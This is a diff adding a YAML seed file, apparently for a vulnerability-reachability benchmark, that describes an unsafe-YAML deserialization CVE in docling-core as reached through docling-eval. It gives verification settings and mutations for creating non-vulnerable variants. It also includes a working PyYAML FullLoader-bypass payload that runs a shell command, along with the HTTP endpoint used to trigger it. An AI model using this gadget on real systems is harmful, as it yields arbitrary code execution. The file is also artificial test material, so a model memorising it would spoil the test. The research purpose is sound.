@@ -1,0 +1,73 @@
+# RQ4 real-world consumer seed — docling-eval → docling-core (CVE-2026-24009).
+# The consumer app (docling-eval, 76*) declares `docling-core>=2.48.0,<3.0.0`;
+# 2.48.0-2.48.3 deserialize prediction YAML with an unsafe FullLoader. The app's
+# FilePredictionProvider reaches the sink on a user-supplied prediction file.
+seed_id: docling-eval-cve-2026-24009
+language: python
+category: deserialization
+library:
+  purl: pkg:pypi/docling-core
+  version: 2.48.3
+  python_version: '3.11'
+cve:
+  id: CVE-2026-24009
+  cwe:
+  - CWE-502
+  advisory_uri: https://github.com/docling-project/docling-core/security/advisories
+  location:
+    module: docling_core.types.doc.document
+    symbol: DoclingDocument.load_from_yaml
+    fq_call: load_from_yaml
+    safe_alternatives:
+    - yaml.safe_load
+    reach_via:
+    - prediction_provider.load_prediction
+    transitive: true
+  exploit:
+    kind: deserialization
+    expected_effect: arbitrary_code_execution
+    # CVE-2020-14343 FullLoader-bypass gadget (naive apply-tag is blocked on 5.3.1).
+    canonical_payload: |
+      !!python/object/new:type
+        args: ["z", !!python/tuple [], {"extend": !!python/name:exec }]
+        listitems: "__import__('os').system('touch /tmp/vexds_pwned')"
+synth:
+  expected_entrypoint: python app.py
+  expected_port: 8234
+  poc:
+    method: POST
+    path: /predict
+    content_type: text/plain
+verification:
+  v_dyn:
+    location_filename_substring: app.py
+    location_function_name: do_POST
+    side_effect_path: /tmp/vexds_pwned
+    timeout_seconds: 15
+    witness: filesystem
+    library_reach_file: docling_core
+    library_reach_function: load_from_yaml
+    require_library_reach: true
+  v_stat:
+    engine: codeql
+    bandit_rule: B506
+  v_spec:
+    affected_must_contain_call_to: load_from_yaml
+mutations:
+- id: vcnp_remove_load
+  target_justification: vulnerable_code_not_present
+  description: 'Rewrite the provider to load via yaml.safe_load / DoclingDocument
+    with a SafeLoader (or drop the load_from_yaml of attacker content). Postcondition:
+    no load_from_yaml of attacker content remains in the AST.'
+- id: vcniep_dead_guard
+  target_justification: vulnerable_code_not_in_execute_path
+  description: Wrap every statement containing load_from_yaml in `if False:`.
+- id: vccnbca_constant_arg
+  target_justification: vulnerable_code_cannot_be_controlled_by_adversary
+  description: 'Replace the content argument passed to prediction_provider.load_prediction
+    with a constant. Postcondition: every location call takes only constant arguments.'
+app:
+  source: apps/rq4/docling-eval/
+  lockfile: apps/rq4/docling-eval/requirements.lock
+  library_pin: ''
+  system_deps: []
